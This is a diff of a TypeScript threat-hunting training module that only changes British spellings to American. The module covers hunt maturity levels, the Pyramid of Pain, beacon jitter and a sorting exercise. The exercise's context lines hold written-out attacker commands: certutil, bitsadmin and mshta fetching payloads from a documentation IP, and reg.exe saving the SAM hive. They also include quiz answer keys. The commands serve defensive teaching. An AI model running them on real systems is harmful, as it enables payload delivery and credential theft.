@@ -136,13 +136,13 @@ export const THREAT_HUNTING_FUNDAMENTALS: RoomExperience = {
         kind: "inspect",
         title: "Five Hunt Teams on the Maturity Ladder",
         prompt: "The board's next question is how good a hunt team is meant to be. HMM, the Hunting Maturity Model by David Bianco, rates how much hunting a team can do on its own, from HMM0 to HMM4. Theresa rates Alderney at HMM2. Open each peer team's notes and see where it lands.",
-        artifact: "Peer review notes · five hunt programmes in the sector",
+        artifact: "Peer review notes · five hunt programs in the sector",
         items: [
-          { id: "t3", text: "Stellis Logic writes its own hunt procedures for its own design farm, and invents new ways to analyse that data.", tag: "HMM3 Innovative", tone: "trust", note: "The step up from following recipes to writing them." },
+          { id: "t3", text: "Stellis Logic writes its own hunt procedures for its own design farm, and invents new ways to analyze that data.", tag: "HMM3 Innovative", tone: "trust", note: "The step up from following recipes to writing them." },
           { id: "t0", text: "Kittiwake Foundry waits for the antivirus and the SIEM to speak, and keeps nine days of logs.", tag: "HMM0 Initial", tone: "warn", note: "Alert-driven, with little routine data. Evade the alerts and you are invisible here." },
           { id: "t4", text: "Tamarisk Devices writes its own procedures too, and each one that works becomes a scheduled rule by the next morning, so its hunters are free for the next idea.", tag: "HMM4 Leading", tone: "trust", note: "Everything at HMM3, plus automation. Hunters stop repeating what a machine can now do." },
           { id: "t1", text: "Pellham Optics pastes the IPs, domains and hashes from each vendor report into the SIEM search bar.", tag: "HMM1 Minimal", tone: "warn", note: "Still alert-driven, with indicator searches on top. This is the first limited form of hunting." },
-          { id: "t2", text: "Corran Wafer keeps a year of data and runs the community's published hunt queries every week.", tag: "HMM2 Procedural", tone: "info", note: "Plenty of data, and procedures that other people created. Most programmes sit here, Alderney included." },
+          { id: "t2", text: "Corran Wafer keeps a year of data and runs the community's published hunt queries every week.", tag: "HMM2 Procedural", tone: "info", note: "Plenty of data, and procedures that other people created. Most programs sit here, Alderney included." },
         ],
       },
       {
@@ -158,9 +158,9 @@ export const THREAT_HUNTING_FUNDAMENTALS: RoomExperience = {
           { id: "h", text: "The SHA-256 of the loader in the report's appendix", bucket: "low", why: "Recompile with one byte changed and the hash is new. It still matches last month's file, and nothing else." },
           { id: "ip", text: "Command server address 203.0.113.77", bucket: "low", why: "A rented server takes minutes to replace." },
           { id: "dom", text: "Domain cdn-fabtools.example", bucket: "low", why: "Another registration, another name. It costs them a few pounds and a coffee." },
-          { id: "tool", text: "The custom tunnelling tool the group wrote for itself", bucket: "mid", why: "Losing a tool hurts. They must buy or write another and test it, and that takes real time. It still isn't how they think." },
+          { id: "tool", text: "The custom tunneling tool the group wrote for itself", bucket: "mid", why: "Losing a tool hurts. They must buy or write another and test it, and that takes real time. It still isn't how they think." },
           { id: "arc", text: "Their own file archiver, with its unusual command-line switches", bucket: "mid", why: "Detect the tool and they swap it for another archiver in a few days. The need to archive stays." },
-          { id: "ntds", text: "Copying the domain database with ntdsutil to reach every password hash", bucket: "high", why: "New server, new loader, same need. To get every hash they must reach that database, so the behaviour keeps showing up whatever tools carry it." },
+          { id: "ntds", text: "Copying the domain database with ntdsutil to reach every password hash", bucket: "high", why: "New server, new loader, same need. To get every hash they must reach that database, so the behavior keeps showing up whatever tools carry it." },
           { id: "split", text: "Splitting design files into 100 MB parts before sending them out", bucket: "high", why: "This is how they get big files past size limits. A new tool can do the splitting, and the pattern of many equal parts remains." },
           { id: "night", text: "Using an approved remote-admin tool to move between engineers' machines at night", bucket: "high", why: "It works because it looks like IT. Dropping it means building a whole new way of moving, and that is the top of the pyramid: tactics, techniques and procedures (TTPs)." },
         ],
@@ -170,8 +170,8 @@ export const THREAT_HUNTING_FUNDAMENTALS: RoomExperience = {
           points: [
             "The pyramid ranks what you can detect by how much pain it causes the attacker to change it.",
             "At the bottom sit hash values, IP addresses and domain names. In the middle sit their tools. At the top sit **TTPs**: tactics, techniques and procedures.",
-            "A search for an indicator matches the past. A search for a behaviour goes on working when the tools change.",
-            "Moving from indicators to behaviour is the biggest step a SOC team can take.",
+            "A search for an indicator matches the past. A search for a behavior goes on working when the tools change.",
+            "Moving from indicators to behavior is the biggest step a SOC team can take.",
           ],
           example: {
             label: "A worked read: a car-theft crew",
@@ -194,7 +194,7 @@ export const THREAT_HUNTING_FUNDAMENTALS: RoomExperience = {
         checks: [
           { name: "Threat", question: "Does it name a technique or a class of attacker?" },
           { name: "Where", question: "Does it name the assets or the data source?" },
-          { name: "Behaviour", question: "Does it say what you would expect to see?" },
+          { name: "Behavior", question: "Does it say what you would expect to see?" },
           { name: "Can fail", question: "Could a search come back and prove it wrong?" },
         ],
         scenarios: [
@@ -208,7 +208,7 @@ export const THREAT_HUNTING_FUNDAMENTALS: RoomExperience = {
           title: "Three parts and one test",
           fold: true,
           points: [
-            "A hunt **hypothesis** has three parts: the threat or technique, where the evidence would appear, and the behaviour you would expect to see.",
+            "A hunt **hypothesis** has three parts: the threat or technique, where the evidence would appear, and the behavior you would expect to see.",
             "The test: it must be **falsifiable**. Some result has to be able to prove it wrong.",
             "Ideas come from threat reports, your own past incidents, MITRE ATT&CK, red team findings and unexplained spikes in the data.",
           ],
@@ -217,7 +217,7 @@ export const THREAT_HUNTING_FUNDAMENTALS: RoomExperience = {
             lines: [
               "Threat: a departing employee collecting patient letters.",
               "Where: file-server access logs for the records share.",
-              "Behaviour: one account opening far more files than its own 30-day baseline during its notice period.",
+              "Behavior: one account opening far more files than its own 30-day baseline during its notice period.",
               "How it fails: everyone on notice stays inside their baseline. Refuted, in writing.",
             ],
           },
@@ -237,7 +237,7 @@ export const THREAT_HUNTING_FUNDAMENTALS: RoomExperience = {
           { id: "e", text: "Run it across the HR laptops and collect what returns", note: "Running the query is the shortest step in the cycle." },
         ],
         order: ["f", "i", "c", "e", "a", "d", "v"],
-        doneNote: "Formulate, identify the data, create the query, execute, analyse, document, convert. A confirmed finding is also a live incident, and the room comes back to that.",
+        doneNote: "Formulate, identify the data, create the query, execute, analyze, document, convert. A confirmed finding is also a live incident, and the room comes back to that.",
         primer: {
           title: "A hunt is an experiment",
           fold: true,
@@ -365,7 +365,7 @@ export const THREAT_HUNTING_FUNDAMENTALS: RoomExperience = {
           {
             id: "scope", ask: "Line 2: keep only what the hypothesis is about.",
             choices: [
-              { id: "a", text: "| search Service_Name=PSEXESVC", why: "One row, and you've gone back to hunting a name. PsExec's -r switch renames the remote service, so this only proves that nobody left the default. H1 is about a behaviour on a set of hosts.", apply: { op: "where", col: "Service_Name", test: "ieq", value: "PSEXESVC" } },
+              { id: "a", text: "| search Service_Name=PSEXESVC", why: "One row, and you've gone back to hunting a name. PsExec's -r switch renames the remote service, so this only proves that nobody left the default. H1 is about a behavior on a set of hosts.", apply: { op: "where", col: "Service_Name", test: "ieq", value: "PSEXESVC" } },
               { id: "b", text: "| search Service_Account=LocalSystem", why: "Twenty-nine of 32 rows stay. Nearly every service runs as LocalSystem, so this filter removes almost nothing, and the workstations are still in your count.", apply: { op: "where", col: "Service_Account", test: "ieq", value: "LocalSystem" } },
               { id: "c", text: "| search host=ASC-DSN-*", right: true, why: "Twenty-seven rows, all from the design servers H1 named. Now the count compares like with like: a workstation agent in the same stack would only blur what's rare among servers.", apply: { op: "where", col: "host", test: "has", value: "ASC-DSN-" } },
             ],
@@ -525,7 +525,7 @@ export const THREAT_HUNTING_FUNDAMENTALS: RoomExperience = {
             "A **beacon** is malware calling its command and control (C2) server on a timer to ask for work.",
             "Most implants add **jitter**, a random spread around the sleep time. A 900-second sleep with 5% jitter lands between 855 and 945, so expect a narrow band, not one exact number.",
             "A check-in with no work behind it brings back a small reply, and the size barely changes.",
-            "A timer alone proves nothing, because licence checks and updaters keep time as well. Next ask how many hosts talk to that destination.",
+            "A timer alone proves nothing, because license checks and updaters keep time as well. Next ask how many hosts talk to that destination.",
           ],
           example: {
             label: "A worked read: a timer that turns out to be yours",
@@ -587,8 +587,8 @@ export const THREAT_HUNTING_FUNDAMENTALS: RoomExperience = {
           { id: "b5", label: "Sector sample: one implant across a whole team", bad: true, values: { jitter: 12, hosts: 11 } },
           { id: "b6", label: "Sector sample: implant with very wide jitter", bad: true, values: { jitter: 38, hosts: 1 } },
           { id: "n1", label: "Asset agent check-in", bad: false, values: { jitter: 2, hosts: 612 } },
-          { id: "n2", label: "EDA licence portal", bad: false, values: { jitter: 4, hosts: 14 } },
-          { id: "n3", label: "Patch catalogue check", bad: false, values: { jitter: 6, hosts: 31 } },
+          { id: "n2", label: "EDA license portal", bad: false, values: { jitter: 4, hosts: 14 } },
+          { id: "n3", label: "Patch catalog check", bad: false, values: { jitter: 6, hosts: 31 } },
           { id: "n4", label: "Weather widget on the lobby screen", bad: false, values: { jitter: 3, hosts: 1 } },
           { id: "n5", label: "Share price ticker on two finance PCs", bad: false, values: { jitter: 28, hosts: 2 } },
           { id: "n6", label: "Foundry partner's status API, polled by a script", bad: false, values: { jitter: 8, hosts: 5 } },
@@ -656,17 +656,17 @@ export const THREAT_HUNTING_FUNDAMENTALS: RoomExperience = {
       },
       {
         kind: "sort",
-        title: "Name, Hash or Behaviour?",
+        title: "Name, Hash or Behavior?",
         prompt: "Alderney's EDR keeps a list of known attack tools. Theresa wants the team to be honest about what that list can and can't do. These all turned up in the sector's reports. For each one, decide what would actually catch it.",
         buckets: [
           { id: "list", label: "The list can catch it" },
-          { id: "act", label: "Only its behaviour gives it away" },
+          { id: "act", label: "Only its behavior gives it away" },
         ],
         items: [
           { id: "b1", text: "certutil.exe -urlcache -f http://203.0.113.20/a.bin a.bin", bucket: "act", why: "certutil.exe ships with Windows and is Microsoft-signed. Its name and hash are the same on every PC. A certificate tool fetching a file from a bare IP is the tell." },
           { id: "b2", text: "bitsadmin.exe /transfer j http://203.0.113.20/b.bin C:\\ProgramData\\b.bin", bucket: "act", why: "A built-in Windows transfer tool, signed and everywhere. What stands out is the destination and the folder." },
           { id: "b3", text: "reg.exe save HKLM\\SAM C:\\ProgramData\\s.hiv", bucket: "act", why: "reg.exe is a daily admin tool. Saving the SAM hive to a shared folder is what makes it suspicious, and no list of bad files will ever say so." },
-          { id: "b4", text: "mshta.exe http://203.0.113.20/p.hta", bucket: "act", why: "Signed and built in. An HTA fetched straight from a remote address is the behaviour to hunt." },
+          { id: "b4", text: "mshta.exe http://203.0.113.20/p.hta", bucket: "act", why: "Signed and built in. An HTA fetched straight from a remote address is the behavior to hunt." },
           { id: "l1", text: "nc.exe, a public netcat build, dropped into C:\\ProgramData", bucket: "list", why: "A known hacking tool with a stable public hash, and it has no business on a design workstation. This is what such a list is for." },
           { id: "l2", text: "rclone.exe, public build, downloaded to a workstation that has never used it", bucket: "list", why: "A public binary that isn't part of Windows or the software baseline, so a hash or name entry can match it." },
           { id: "l3", text: "The exact loader build named in last week's intel feed", bucket: "list", why: "An unchanged file with a published hash. It works once, against that build." },
